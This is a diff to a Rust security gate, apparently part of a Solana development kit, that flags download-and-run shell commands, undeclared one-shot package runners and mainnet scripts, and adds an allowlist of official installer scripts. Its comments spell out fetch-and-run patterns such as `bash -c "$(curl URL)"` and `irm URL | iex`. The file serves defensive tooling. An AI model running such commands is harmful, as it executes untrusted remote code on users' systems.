@@ -10,16 +10,19 @@
 //!    interpreter running a fetched script as `-c` code (`bash -c "$(curl URL)"`, `eval`);
 //! 3. PowerShell `iex (iwr URL)` / `irm URL | iex`;
 //! 4. one-shot package runners (`npx`, `npm exec`, `pnpm dlx`, `pnpx`, `yarn dlx`, `bunx`,
-//!    `uvx`, `uv tool run`, `pipx run`) of a package the project does not declare;
+//!    `uvx`, `uv tool run`, `pipx run`) of a package from a repository or a URL; from Medium, of
+//!    one from another registry and of any package the project does not declare;
 //! 5. `cargo install --git` from anything but the official Solana, Anza and Anchor orgs;
 //! 6. a Node script (`node`, `ts-node`, `tsx`, `bun`, `deno`, directly or behind a runner) run
 //!    while the command, `ANCHOR_PROVIDER_URL` or `Anchor.toml` names mainnet: it can send
 //!    transactions no other gate sees.
 //!
-//! Every finding asks (a deny at High; the headless module turns the ask into a deny). Forms
-//! 1–3 follow `supply_chain.exec_install_scripts` like the secrets gate's installer check, and
-//! a download from a known installer host is left alone. Pure apart from reading the project
-//! manifests and `Anchor.toml` (size-capped) when a runner or script appears; no process.
+//! Every finding asks (a deny at High). A headless run denies the ask, except that
+//! `CONFIRM_MAINNET` lets a mainnet script through ([`crate::headless`]). Forms 1–3 follow
+//! `supply_chain.exec_install_scripts` like the secrets gate's installer check, and a download
+//! from a known installer host, or of an official installer script, is left alone. Pure apart
+//! from reading the project manifests and `Anchor.toml` (size-capped) when a runner or script
+//! appears; no process.
 
 use std::io::Read;
 use std::path::Path;
@@ -28,8 +31,10 @@ use crate::context::shell::{self, base_name, SimpleCommand, Word};
 use crate::context::{self, Argv, Network};
 use crate::gate::Verdict;
 use crate::gates::bash::MAX_PARSE_BYTES;
-use crate::policy::tier::Tier;
+use crate::headless::{self, Escape, Unattended};
+use crate::policy::tier::{Tier, TierContext};
 use crate::policy::Policy;
+use crate::verify::rules::deps::launch;
 
 /// Deepest `-c` script re-scanned for pipelines.
 const MAX_DEPTH: usize = 3;
@@ -51,15 +56,46 @@ const TRIGGERS: &[&str] = &[
     "node", "tsx", "deno", "go",
 ];
 
-/// Hosts of the official installers a download-and-run is expected from: Anza's and Solana's
-/// release CDNs (`sh -c "$(curl -sSfL https://release.anza.xyz/stable/install)"`), the
-/// Solana Foundation's one-line installer, and rustup.
+/// Hosts of the official installers a download-and-run is expected from: Anza's release CDN
+/// (`sh -c "$(curl -sSfL https://release.anza.xyz/stable/install)"`), the Solana Foundation's
+/// one-line installer, and rustup. `release.solana.com` serves nothing any more.
 const KNOWN_INSTALLER_HOSTS: &[&str] = &[
     "release.anza.xyz",
-    "release.solana.com",
     "solana-install.solana.workers.dev",
     "sh.rustup.rs",
     "static.rust-lang.org",
+];
+
+/// Official installer scripts a download-and-run is expected from, as the exact host and path
+/// (lowercased, as [`download_dests`] gives it) their projects document: bun, uv, pnpm, Deno, Poetry,
+/// Foundry, Docker, Surfpool, the Solana Foundation, Claude Code, Homebrew, cargo-binstall, nvm and
+/// NodeSource, the last two with a version in the path ([`installer_path`]). The rest of the host is
+/// not trusted: `raw.githubusercontent.com` serves anyone's file.
+const KNOWN_INSTALLER_SCRIPTS: &[(&str, &str)] = &[
+    ("bun.com", "/install"),
+    ("bun.sh", "/install"),
+    ("astral.sh", "/uv/install.sh"),
+    ("get.pnpm.io", "/install.sh"),
+    ("deno.land", "/install.sh"),
+    ("install.python-poetry.org", "/"),
+    ("foundry.paradigm.xyz", "/"),
+    ("get.docker.com", "/"),
+    ("run.surfpool.run", "/"),
+    (
+        "raw.githubusercontent.com",
+        "/solana-developers/solana-install/main/install.sh",
+    ),
+    ("claude.ai", "/install.sh"),
+    (
+        "raw.githubusercontent.com",
+        "/homebrew/install/head/install.sh",
+    ),
+    (
+        "raw.githubusercontent.com",
+        "/cargo-bins/cargo-binstall/main/install-from-binstall-release.sh",
+    ),
+    ("raw.githubusercontent.com", "/nvm-sh/nvm/v*/install.sh"),
+    ("deb.nodesource.com", "/setup_*.x"),
 ];
 
 /// npm packages a runner may fetch without being declared:
@@ -69,7 +105,7 @@ const KNOWN_INSTALLER_HOSTS: &[&str] = &[
 /// - `helius-mcp`, `helius-cli`: Helius's published tools, which the kit's MCP config names.
 /// - `codama`, `solana-mobile`, `@colosseum-org/copilot-connect`: run by the kit's own commands
 ///   (`/generate-idl-client`, `/scaffold`, `/doctor`). [`HIGH_NPM_ALLOW`] must stay a subset of
-///   this list, or a package would pass at High and ask at Relaxed.
+///   this list, or a package would pass at High and ask at Medium.
 const NPM_ALLOW: &[&str] = &[
     "create-solana-dapp",
     "create-next-app",
@@ -240,7 +276,8 @@ enum Finding {
     Mainnet(String),
     /// Fetched code executed; the text is the reason.
     FetchRun(String),
-    /// A runner fetching an undeclared package, or a cargo install from an unlisted repo.
+    /// A runner or a cargo install running code from a repository, a URL or another registry,
+    /// or (from Medium) a package the project does not declare.
     Unpinned(String),
 }
 
@@ -256,19 +293,48 @@ pub fn decide(command: &str, cwd: &Path, policy: &Policy, tier: Tier) -> Option<
     let install = policy.supply_chain.exec_install_scripts.as_str();
     found.retain(|f| !(matches!(f, Finding::FetchRun(_)) && install == "allow"));
     found.sort();
-    let finding = found.into_iter().next()?;
+    // The strictest verdict, the strongest finding's on a tie: one a headless run lets through
+    // never hides another.
+    found
+        .into_iter()
+        .filter_map(|f| finding_verdict(f, install, policy, tier))
+        .reduce(|best, v| match (&best, &v) {
+            (Verdict::Ask(_), Verdict::Deny(_)) => v,
+            _ => best,
+        })
+}
+
+/// One finding's verdict: a deny at High, else an ask. When headless ([`crate::headless`]), a
+/// mainnet script, which can send real transactions, needs the mainnet escape, and the others
+/// are denied: nobody is there to look at where the code comes from.
+fn finding_verdict(
+    finding: Finding,
+    install: &str,
+    policy: &Policy,
+    tier: Tier,
+) -> Option<Verdict> {
     let deny = tier == Tier::High || (matches!(finding, Finding::FetchRun(_)) && install == "deny");
-    let reason = match finding {
-        Finding::Mainnet(r) | Finding::FetchRun(r) | Finding::Unpinned(r) => r,
+    let (reason, mainnet) = match finding {
+        Finding::Mainnet(r) => (r, true),
+        Finding::FetchRun(r) | Finding::Unpinned(r) => (r, false),
     };
-    Some(if deny {
-        Verdict::Deny(match tier {
+    if deny {
+        return Some(Verdict::Deny(match tier {
             Tier::High => format!("{reason} Denied at tier high."),
             _ => reason,
-        })
-    } else {
-        Verdict::Ask(reason)
-    })
+        }));
+    }
+    if !mainnet {
+        return Some(Verdict::Ask(reason));
+    }
+    let runtime = TierContext {
+        tier,
+        ..policy.runtime
+    };
+    match headless::verdict(&runtime, Unattended::Confirm(Escape::Mainnet), reason) {
+        Verdict::NoOpinion => None,
+        v => Some(v),
+    }
 }
 
 /// The byte prefilter: whether `command`, lowercased with quotes and backslashes removed, holds
@@ -306,13 +372,13 @@ fn scan(text: &str, cwd: &Path, tier: Tier, depth: usize, out: &mut Vec<Finding>
     if let Some(reason) = download_then_run(&parsed) {
         out.push(Finding::FetchRun(reason));
     }
-    for cmd in &parsed.commands {
+    for (index, cmd) in parsed.commands.iter().enumerate() {
         if let Some(reason) = fetched_code(cmd) {
             out.push(Finding::FetchRun(reason));
         }
         let words = effective_words(&cmd.words);
         for reason in [
-            runner(words, cwd, tier),
+            runner(words, cwd, tier, user_mcp_config),
             cargo_install(words, cwd, tier),
             go_fetch(words, cwd, tier),
             uv_run_with(words, cwd, tier),
@@ -322,7 +388,7 @@ fn scan(text: &str, cwd: &Path, tier: Tier, depth: usize, out: &mut Vec<Finding>
         {
             out.push(Finding::Unpinned(reason));
         }
-        if let Some(reason) = mainnet_script(cmd, text, cwd) {
+        if let Some(reason) = mainnet_script(cmd, text, cwd, provider_network(&parsed, index)) {
             out.push(Finding::Mainnet(reason));
         }
         // Pipelines inside `bash -c '…'` are invisible to the parse's flat command list.
@@ -1183,20 +1249,44 @@ fn all_known_installers(dests: &[String]) -> bool {
     !dests.is_empty() && dests.iter().all(|u| known_installer(u))
 }
 
-/// The host of a URL, lowercased, without userinfo or port.
+/// The host of a URL, lowercased, without userinfo or port. A backslash ends the host too, as
+/// for the clients that read URLs the WHATWG way.
 fn url_host(url: &str) -> Option<String> {
     let (_, rest) = url.split_once("://")?;
-    let end = rest.find(['/', '?', '#']).unwrap_or(rest.len());
+    let end = rest.find(['/', '\\', '?', '#']).unwrap_or(rest.len());
     let authority = &rest[..end];
     let host_port = authority.rsplit('@').next().unwrap_or(authority);
     let host = host_port.split(':').next().unwrap_or(host_port);
     Some(host.to_ascii_lowercase())
 }
 
-/// Whether `url` is an `https://` URL on a [`KNOWN_INSTALLER_HOSTS`] host.
+/// Whether `url` is an `https://` URL on a [`KNOWN_INSTALLER_HOSTS`] host, or exactly one of
+/// [`KNOWN_INSTALLER_SCRIPTS`]: no user, port, query or fragment.
 fn known_installer(url: &str) -> bool {
-    url.starts_with("https://")
-        && url_host(url).is_some_and(|h| KNOWN_INSTALLER_HOSTS.contains(&h.as_str()))
+    let Some(rest) = url.strip_prefix("https://") else {
+        return false;
+    };
+    let (host, path) = rest.split_at(rest.find('/').unwrap_or(rest.len()));
+    url_host(url).is_some_and(|h| KNOWN_INSTALLER_HOSTS.contains(&h.as_str()))
+        || KNOWN_INSTALLER_SCRIPTS
+            .iter()
+            .any(|(h, p)| host.eq_ignore_ascii_case(h) && installer_path(p, path))
+}
+
+/// Whether a URL's `path` is the `known` one: `/` is also no path at all, and `*` stands for a
+/// version (`22`, `0.41.0`), `lts` or `current`.
+fn installer_path(known: &str, path: &str) -> bool {
+    match known.split_once('*') {
+        Some((before, after)) => path
+            .strip_prefix(before)
+            .and_then(|rest| rest.strip_suffix(after))
+            .is_some_and(|version| {
+                let number =
+                    |part: &str| !part.is_empty() && part.bytes().all(|b| b.is_ascii_digit());
+                matches!(version, "lts" | "current") || version.split('.').all(number)
+            }),
+        None => path == known || (known == "/" && path.is_empty()),
+    }
 }
 
 /// The last path segment of a URL, scheme or not (what `curl -O` and `wget` name the file).
@@ -1226,22 +1316,100 @@ struct RunnerCall {
     /// The packages came from the command word (`npx tsc`), so a local bin of that name runs
     /// without a download.
     from_command: bool,
+    /// A flag names a registry or index other than [`USUAL_REGISTRIES`], or another URL.
+    other_registry: bool,
+    /// What it runs is a script runtime given a URL ([`runs_url`]).
+    runs_url: bool,
 }
 
-/// An ask reason when `cmd` runs a one-shot runner of a package `cwd`'s project does not
-/// declare and the allowlists do not name.
-fn runner(words: &[Word], cwd: &Path, tier: Tier) -> Option<String> {
+/// Flags that name a registry or an index.
+const REGISTRY_FLAGS: &[&str] = &[
+    "--registry",
+    "--index",
+    "--index-url",
+    "--default-index",
+    "--extra-index-url",
+    "-i",
+];
+
+/// Packages that run a script given as a path or a URL.
+const SCRIPT_RUNTIMES: &[&str] = &["tsx", "ts-node", "node", "deno", "bun", "vite-node", "esno"];
+
+/// Whether what a runner runs is a [`SCRIPT_RUNTIMES`] package whose script is a URL (`npx deno
+/// run -A https://…`). The script is the first path or URL after it.
+fn runs_url(words: &[Word]) -> bool {
+    let Some((runtime, args)) = words.split_first() else {
+        return false;
+    };
+    let script = args
+        .iter()
+        .find(|w| !w.text.starts_with('-') && w.text.contains(['/', '.', ':']));
+    SCRIPT_RUNTIMES.contains(&npm_name(&runtime.text).as_str())
+        && script.is_some_and(|w| {
+            let code = |c: char| c.is_whitespace() || "('\"`".contains(c);
+            w.text.contains("://") && !w.text.contains(code)
+        })
+}
+
+/// The hosts npm, Yarn, uv and pipx fetch from by default, and two public npm registries as open
+/// as those.
+const USUAL_REGISTRIES: &[&str] = &[
+    "registry.npmjs.org",
+    "registry.yarnpkg.com",
+    "pypi.org",
+    "npm.pkg.github.com",
+    "npm.jsr.io",
+];
+
+/// Whether `url` is an `https://` URL on a [`USUAL_REGISTRIES`] host.
+fn is_usual_registry(url: &str) -> bool {
+    url.starts_with("https://")
+        && url_host(url).is_some_and(|h| USUAL_REGISTRIES.contains(&h.as_str()))
+}
+
+/// Whether a package spec names anything but a package of the registry: a URL, a git source, a
+/// `host:user/repo` or `user/repo` shorthand, an alias. A registry's names, versions and tags
+/// hold no `/` (after an npm scope) and no `:`.
+fn is_remote_spec(spec: &str) -> bool {
+    let rest = match spec.strip_prefix('@') {
+        Some(scoped) => scoped.split_once('/').map_or(scoped, |(_, name)| name),
+        None => spec,
+    };
+    rest.contains(['/', ':'])
+}
+
+/// A reason when `words` run a one-shot runner of a package from a repository or a URL, or of a
+/// script runtime given a URL. From Medium also of one from another registry, and of a package
+/// `cwd`'s project does not declare and the allowlists do not name: `npm install` fetches the
+/// same package and is not gated, so below Medium the runner is not either. At Medium a package
+/// the project's `.mcp.json` or the user's MCP config (`user_mcp`) starts a server from counts as
+/// declared ([`mcp_packages`]).
+fn runner(
+    words: &[Word],
+    cwd: &Path,
+    tier: Tier,
+    user_mcp: impl FnOnce() -> Option<serde_json::Value>,
+) -> Option<String> {
     let call = runner_call(words)?;
     let mut project: Option<Project> = None;
+    let mut user_mcp = Some(user_mcp);
+    let mut mcp: Option<Vec<(Ecosystem, String)>> = None;
     for pkg in &call.packages {
         let spec = pkg.text.as_str();
         if !pkg.dynamic && is_local_spec(spec) {
             continue;
         }
-        let name = match call.eco {
-            Ecosystem::Npm => npm_name(spec),
-            Ecosystem::Python => py_name(spec),
-        };
+        // A name, allowlisted or declared, vouches for what the usual registry holds under it:
+        // `name@https://…` is whatever the URL serves. Another registry, as a company runs its
+        // own, is judged from Medium.
+        if is_remote_spec(spec) || (call.other_registry && tier >= Tier::Medium) {
+            return Some(format!(
+                "`{}` downloads and runs `{}` from outside the usual registry, so its name says \
+                 nothing about the code — approve only if you trust that source.",
+                call.tool, pkg.text
+            ));
+        }
+        let name = package_name(call.eco, spec);
         let allowed = if tier == Tier::High {
             HIGH_NPM_ALLOW.contains(&name.as_str())
         } else {
@@ -1251,8 +1419,22 @@ fn runner(words: &[Word], cwd: &Path, tier: Tier) -> Option<String> {
             continue;
         }
         if !pkg.dynamic {
+            // `npx tsc` runs an installed `node_modules/.bin/tsc`; with a version or a scope,
+            // or through a `dlx` runner, the registry package is fetched whatever is installed.
+            let bin = (call.from_command
+                && LOCAL_BIN_RUNNERS.contains(&call.tool.as_str())
+                && !spec.is_empty()
+                && !spec.contains(['@', '/']))
+            .then_some(spec);
             let project = project.get_or_insert_with(|| Project::load(cwd, call.eco));
-            if project.declares(&name, call.eco, call.from_command) {
+            if project.declares(&name, call.eco, bin) {
+                continue;
+            }
+            let mcp = mcp.get_or_insert_with(|| {
+                let user = user_mcp.take().and_then(|load| load());
+                mcp_packages(cwd, user.as_ref())
+            });
+            if tier == Tier::Medium && mcp.iter().any(|(eco, p)| *eco == call.eco && *p == name) {
                 continue;
             }
         }
@@ -1260,80 +1442,254 @@ fn runner(words: &[Word], cwd: &Path, tier: Tier) -> Option<String> {
             Ecosystem::Npm => "package.json or its lockfile",
             Ecosystem::Python => "pyproject.toml, requirements or lockfile",
         };
-        return Some(format!(
+        let reason = format!(
             "`{}` downloads and runs `{}`, which this project's {manifest} does not declare — \
              add it as a dependency, or approve if you trust the package.",
             call.tool, pkg.text
-        ));
+        );
+        if tier >= Tier::Medium || call.runs_url {
+            return Some(reason);
+        }
     }
     None
 }
 
+/// Claude Code's user config, which holds the user's MCP servers: `.claude.json` in
+/// `$CLAUDE_CONFIG_DIR`, else in the home directory. Unit tests never read the developer's.
+fn user_mcp_config() -> Option<serde_json::Value> {
+    if cfg!(test) {
+        return None;
+    }
+    let dir = std::env::var_os("CLAUDE_CONFIG_DIR")
+        .filter(|v| !v.is_empty())
+        .map(std::path::PathBuf::from)
+        .or_else(crate::datadir::passwd_home)?;
+    serde_json::from_str(&read_capped(&dir.join(".claude.json"), MAX_LOCK_BYTES)?).ok()
+}
+
+/// The packages the MCP servers of the project and of the user start from with a one-shot
+/// runner (`"command": "npx", "args": ["-y", "@upstash/context7-mcp"]`): the `.mcp.json` files
+/// of `cwd` and its ancestors up to the git toplevel, the top level of the `user` config, and
+/// its entries for those directories. The client runs these commands itself, so running one by
+/// hand fetches nothing new.
+fn mcp_packages(cwd: &Path, user: Option<&serde_json::Value>) -> Vec<(Ecosystem, String)> {
+    let mut packages = Vec::new();
+    let mut add = |config: &serde_json::Value| {
+        for server in launch::project_servers(config)
+            .into_iter()
+            .flat_map(serde_json::Map::values)
+        {
+            packages.extend(server_packages(server));
+        }
+    };
+    if let Some(user) = user {
+        add(user);
+    }
+    let projects = user.and_then(|u| u.get("projects"));
+    for dir in cwd.ancestors().take(MAX_ANCESTORS + 1) {
+        if let Some(config) = read_capped(&dir.join(".mcp.json"), MAX_MANIFEST_BYTES)
+            .and_then(|text| serde_json::from_str::<serde_json::Value>(&text).ok())
+        {
+            add(&config);
+        }
+        let real = crate::localfs::canonicalize(dir).ok();
+        for key in [Some(dir), real.as_deref()].into_iter().flatten() {
+            if let Some(config) = projects.and_then(|p| p.get(key.to_string_lossy().as_ref())) {
+                add(config);
+            }
+        }
+        if crate::localfs::exists(dir.join(".git")) {
+            break;
+        }
+    }
+    packages
+}
+
+/// The packages an MCP server's launch command names to a one-shot runner, also behind another
+/// program (`cmd /c npx -y pkg`).
+fn server_packages(server: &serde_json::Value) -> Vec<(Ecosystem, String)> {
+    let arg = |v: &serde_json::Value| v.as_str().map(str::to_string);
+    let words: Vec<Word> = server
+        .get("command")
+        .and_then(arg)
+        .into_iter()
+        .chain(
+            server
+                .get("args")
+                .and_then(serde_json::Value::as_array)
+                .into_iter()
+                .flatten()
+                .filter_map(arg),
+        )
+        .map(|text| Word {
+            text,
+            ..Word::default()
+        })
+        .collect();
+    (0..=2)
+        .filter_map(|skip| words.get(skip..))
+        .find_map(runner_call)
+        .map(|call| {
+            call.packages
+                .iter()
+                .map(|p| (call.eco, package_name(call.eco, &p.text)))
+                .collect()
+        })
+        .unwrap_or_default()
+}
+
+/// The package name of a runner's `spec` in `eco`.
+fn package_name(eco: Ecosystem, spec: &str) -> String {
+    match eco {
+        Ecosystem::Npm => npm_name(spec),
+        Ecosystem::Python => py_name(spec),
+    }
+}
+
+/// Options of the npm-ecosystem runners that name a package, and those that take another value.
+const NPM_PACKAGE_OPTIONS: &[&str] = &["-p", "--package"];
+const NPM_VALUE_OPTIONS: &[&str] = &[
+    "-c",
+    "--call",
+    "--cache",
+    "--registry",
+    "--prefix",
+    "-w",
+    "--workspace",
+    "--userconfig",
+    "--globalconfig",
+    "--loglevel",
+    "--node-options",
+    "--script-shell",
+    "--before",
+    "--tag",
+    "--scope",
+    "--omit",
+    "--include",
+    "--proxy",
+    "--https-proxy",
+    "--fetch-retries",
+    "--fetch-timeout",
+    "--allow-scripts",
+    // pnpm's.
+    "--allow-build",
+    "--reporter",
+    "-C",
+    "--dir",
+    "-F",
+    "--filter",
+];
+
+/// The same of the Python runners.
+const PY_PACKAGE_OPTIONS: &[&str] = &["--from", "-w", "--with", "--spec", "--with-editable"];
+const PY_VALUE_OPTIONS: &[&str] = &[
+    "-p",
+    "--python",
+    "--python-platform",
+    "--python-preference",
+    "--index",
+    "--index-url",
+    "--default-index",
+    "--extra-index-url",
+    "-i",
+    "-f",
+    "--find-links",
+    "--index-strategy",
+    "--keyring-provider",
+    "--allow-insecure-host",
+    "--directory",
+    "--project",
+    "--config-file",
+    "--cache-dir",
+    "--env-file",
+    "--with-requirements",
+    "-c",
+    "--constraints",
+    "-b",
+    "--build-constraints",
+    "--overrides",
+    "--exclude-newer",
+    "--resolution",
+    "--prerelease",
+    "--fork-strategy",
+    "--link-mode",
+    "-P",
+    "--upgrade-package",
+    "--refresh-package",
+    "--reinstall-package",
+    "--no-build-package",
+    "--no-binary-package",
+    "-C",
+    "--config-setting",
+    "--torch-backend",
+    "--color",
+    "--pip-args",
+];
+
 /// Parse a runner invocation (`npx`, `npm exec|x`, `pnpm dlx`, `pnpx`, `yarn dlx`, `bunx`,
-/// `bun x`, `uvx`, `uv tool run`, `pipx run`).
+/// `bun x`, `uvx`, `uv tool run`, `pipx run`), its options also before the subcommand.
 fn runner_call(words: &[Word]) -> Option<RunnerCall> {
     let program = base_name(&words.first()?.text);
-    let sub = |i: usize| words.get(i).map(|w| w.text.as_str());
-    let (tool, eco, start) = match (program.as_str(), sub(1), sub(2)) {
-        ("npx" | "pnpx" | "bunx", ..) => (program.clone(), Ecosystem::Npm, 1),
-        ("npm", Some(s @ ("exec" | "x")), _) => (format!("npm {s}"), Ecosystem::Npm, 2),
-        ("pnpm", Some("dlx"), _) => ("pnpm dlx".into(), Ecosystem::Npm, 2),
-        ("yarn", Some("dlx"), _) => ("yarn dlx".into(), Ecosystem::Npm, 2),
-        ("bun", Some("x"), _) => ("bun x".into(), Ecosystem::Npm, 2),
-        ("uvx", ..) => ("uvx".into(), Ecosystem::Python, 1),
-        ("uv", Some("tool"), Some("run" | "x")) => ("uv tool run".into(), Ecosystem::Python, 3),
-        ("pipx", Some("run"), _) => ("pipx run".into(), Ecosystem::Python, 2),
+    let (eco, package_flags, value_flags) = match program.as_str() {
+        "uvx" | "uv" | "pipx" => (Ecosystem::Python, PY_PACKAGE_OPTIONS, PY_VALUE_OPTIONS),
+        _ => (Ecosystem::Npm, NPM_PACKAGE_OPTIONS, NPM_VALUE_OPTIONS),
+    };
+    let next_positional = |from: usize| {
+        let mut i = from;
+        while words.get(i)?.text.starts_with('-') {
+            let option = words[i].text.as_str();
+            let takes_value = package_flags.contains(&option) || value_flags.contains(&option);
+            i += if takes_value { 2 } else { 1 };
+        }
+        Some(i)
+    };
+    let first = next_positional(1);
+    let second = first.and_then(|i| next_positional(i + 1));
+    let sub = |at: Option<usize>| at.and_then(|i| words.get(i)).map(|w| w.text.as_str());
+    let (tool, subcommands) = match (program.as_str(), sub(first), sub(second)) {
+        ("npx" | "pnpx" | "bunx" | "uvx", ..) => (program.clone(), 0),
+        ("npm", Some(s @ ("exec" | "x")), _) => (format!("npm {s}"), 1),
+        ("pnpm" | "yarn", Some("dlx"), _) => (format!("{program} dlx"), 1),
+        ("bun", Some("x"), _) => ("bun x".into(), 1),
+        ("uv", Some("tool"), Some("run" | "x")) => ("uv tool run".into(), 2),
+        ("pipx", Some("run"), _) => ("pipx run".into(), 1),
         _ => return None,
     };
-    // Flags naming packages, and flags taking some other value.
-    let (package_flags, value_flags): (&[&str], &[&str]) = match eco {
-        Ecosystem::Npm => (
-            &["-p", "--package"],
-            &[
-                "-c",
-                "--call",
-                "--cache",
-                "--registry",
-                "--prefix",
-                "-w",
-                "--workspace",
-                "--userconfig",
-            ],
-        ),
-        Ecosystem::Python => (
-            &["--from", "--with", "--spec", "--with-editable"],
-            &[
-                "-p",
-                "--python",
-                "--index",
-                "--index-url",
-                "--default-index",
-                "--extra-index-url",
-                "-i",
-                "--directory",
-                "--project",
-                "--with-requirements",
-                "-c",
-                "--constraints",
-                "--overrides",
-                "--env-file",
-                "--pip-args",
-                "--python-preference",
-            ],
-        ),
+    let is_subcommand = |i: usize| {
+        [first, second]
+            .iter()
+            .take(subcommands)
+            .any(|s| *s == Some(i))
     };
     let mut packages: Vec<Word> = Vec::new();
+    let mut from_command = true;
+    let mut other_registry = false;
     let mut command: Option<&Word> = None;
-    let mut i = start;
+    let mut command_at = words.len();
+    let mut i = 1;
     while let Some(word) = words.get(i) {
         let text = word.text.as_str();
         i += 1;
+        if is_subcommand(i - 1) {
+            continue;
+        }
         if text == "--" {
-            command = words.get(i);
+            if command.is_none() {
+                command = words.get(i);
+                command_at = i;
+            }
             break;
         }
         if !text.starts_with('-') || text == "-" {
-            command = Some(word);
+            if command.is_none() {
+                command = Some(word);
+                command_at = i - 1;
+            }
+            // `npm exec` reads its own flags up to `--`, wherever they stand; the others hand
+            // the rest to the command.
+            if program == "npm" {
+                continue;
+            }
             break;
         }
         // Offline / no-install: nothing is fetched.
@@ -1355,21 +1711,35 @@ fn runner_call(words: &[Word]) -> Option<RunnerCall> {
                 next
             }
         };
+        let mut given = None;
         if package_flags.contains(&name) {
+            // `--with` adds a package to the one the command word names.
+            from_command &= matches!(name, "-w" | "--with" | "--with-editable");
             packages.extend(value(&mut i));
         } else if value_flags.contains(&name) {
-            let _ = value(&mut i);
+            given = value(&mut i);
         }
+        // `--registry`, and npm's `--@scope:registry=…`.
+        let registry = REGISTRY_FLAGS.contains(&name) || name.ends_with(":registry");
+        let usual = registry
+            && given
+                .as_ref()
+                .is_some_and(|v| !v.dynamic && is_usual_registry(&v.text));
+        // `--find-links https://…`
+        let fetched = given.as_ref().is_some_and(|v| v.text.contains("://"));
+        other_registry |= !usual && (registry || fetched);
     }
-    let from_command = packages.is_empty();
     if from_command {
         packages.push(command?.clone());
     }
+    let run = words.get(command_at..).unwrap_or_default();
     Some(RunnerCall {
         tool,
         eco,
         packages,
         from_command,
+        other_registry,
+        runs_url: runs_url(run),
     })
 }
 
@@ -1403,12 +1773,18 @@ fn npm_allowed(name: &str) -> bool {
     NPM_ALLOW.contains(&name) || NPM_ALLOW_SCOPES.iter().any(|s| name.starts_with(s))
 }
 
+/// Runners that run an installed `node_modules/.bin/<command>` before fetching one (`pnpm dlx`,
+/// `yarn dlx` and `pnpx` always fetch).
+const LOCAL_BIN_RUNNERS: &[&str] = &["npx", "npm exec", "npm x", "bunx", "bun x"];
+
 /// The project manifests found from the cwd upwards.
 #[derive(Default)]
 struct Project {
     /// `package.json` dependency names (all four dependency maps).
     npm_deps: Vec<String>,
-    /// Lockfile / manifest text searched for a package name token.
+    /// Package names the npm, pnpm, yarn and bun lockfiles list ([`lockfile_packages`]).
+    npm_locked: Vec<String>,
+    /// Python manifest and lockfile text searched for a package name token.
     texts: Vec<String>,
     /// `node_modules/.bin` directories.
     bin_dirs: Vec<std::path::PathBuf>,
@@ -1431,9 +1807,9 @@ impl Project {
                         "yarn.lock",
                         "bun.lock",
                     ] {
-                        project
-                            .texts
-                            .extend(read_capped(&dir.join(lock), MAX_LOCK_BYTES));
+                        if let Some(text) = read_capped(&dir.join(lock), MAX_LOCK_BYTES) {
+                            project.npm_locked.extend(lockfile_packages(lock, &text));
+                        }
                     }
                     project.bin_dirs.push(dir.join("node_modules").join(".bin"));
                 }
@@ -1464,23 +1840,236 @@ impl Project {
         project
     }
 
-    /// Whether the project declares `name` (or, for a command-word package, has its bin).
-    fn declares(&self, name: &str, eco: Ecosystem, from_command: bool) -> bool {
+    /// Whether the project declares the package `name`, or has `bin` installed: a command the
+    /// runner runs from `node_modules/.bin` instead of fetching a package of that name. A bin
+    /// name a lockfile lists (`"bin": {"tsc": …}`) declares nothing: with nothing installed,
+    /// `npx tsc` fetches the registry package `tsc`.
+    fn declares(&self, name: &str, eco: Ecosystem, bin: Option<&str>) -> bool {
         if self.npm_deps.iter().any(|d| d == name) {
             return true;
         }
-        if eco == Ecosystem::Npm && from_command {
-            let bin = name.rsplit('/').next().unwrap_or(name);
-            if self
-                .bin_dirs
-                .iter()
-                .any(|d| crate::localfs::exists(d.join(bin)))
-            {
-                return true;
+        match eco {
+            Ecosystem::Npm => {
+                let installed = bin.is_some_and(|bin| {
+                    self.bin_dirs
+                        .iter()
+                        .any(|d| crate::localfs::metadata(d.join(bin)).is_ok_and(|m| m.is_file()))
+                });
+                installed || self.npm_locked.iter().any(|p| p == name)
+            }
+            Ecosystem::Python => self.texts.iter().any(|t| contains_name(t, name)),
+        }
+    }
+}
+
+/// Keys of these maps are package names, in every npm-ecosystem lockfile format.
+const DEPENDENCY_MAPS: &[&str] = &[
+    "dependencies",
+    "devDependencies",
+    "optionalDependencies",
+    "peerDependencies",
+    "requires",
+];
+
+/// Deepest lockfile nesting walked for dependency maps; deeper ones list nothing.
+const MAX_LOCK_DEPTH: usize = 64;
+
+/// The package names (lowercased) an npm-ecosystem lockfile lists: its package entries and the
+/// keys of its dependency maps, never the keys of a `bin` map (commands, not packages). A
+/// lockfile that does not parse lists none.
+fn lockfile_packages(file: &str, text: &str) -> Vec<String> {
+    let mut names = Vec::new();
+    match file {
+        "package-lock.json" | "npm-shrinkwrap.json" => {
+            if let Ok(value) = serde_json::from_str::<serde_json::Value>(text) {
+                json_lock_packages(&value, &mut names);
             }
         }
-        self.texts.iter().any(|t| contains_name(t, name))
+        "bun.lock" => {
+            let text = without_trailing_commas(text);
+            if let Ok(value) = serde_json::from_str::<serde_json::Value>(&text) {
+                json_lock_packages(&value, &mut names);
+            }
+        }
+        "pnpm-lock.yaml" => {
+            if let Ok(value) = serde_yaml::from_str::<serde_yaml::Value>(text) {
+                pnpm_lock_packages(&value, &mut names);
+            }
+        }
+        "yarn.lock" => yarn_lock_packages(text, &mut names),
+        _ => {}
     }
+    for name in &mut names {
+        name.make_ascii_lowercase();
+    }
+    names
+}
+
+/// `package-lock.json` (v1 to v3) and `bun.lock`: npm's `packages` keys are install paths
+/// (`node_modules/a/node_modules/b`) and workspace entries carry a `name`; bun's entries are
+/// arrays whose first element is `name@version`. Dependency maps anywhere add their keys.
+fn json_lock_packages(value: &serde_json::Value, names: &mut Vec<String>) {
+    if let Some(packages) = value.get("packages").and_then(|p| p.as_object()) {
+        for (path, entry) in packages {
+            if let Some((_, name)) = path.rsplit_once("node_modules/") {
+                names.push(name.to_string());
+            }
+            if let Some(name) = entry.get("name").and_then(|n| n.as_str()) {
+                names.push(name.to_string());
+            }
+            if let Some(first) = entry.as_array().and_then(|a| a.first()?.as_str()) {
+                names.push(descriptor_name(first).to_string());
+            }
+        }
+    }
+    json_dependency_keys(value, names, 0);
+}
+
+fn json_dependency_keys(value: &serde_json::Value, names: &mut Vec<String>, depth: usize) {
+    if depth > MAX_LOCK_DEPTH {
+        return;
+    }
+    match value {
+        serde_json::Value::Object(map) => {
+            for (key, inner) in map {
+                if let Some(deps) = inner
+                    .as_object()
+                    .filter(|_| DEPENDENCY_MAPS.contains(&key.as_str()))
+                {
+                    names.extend(deps.keys().cloned());
+                }
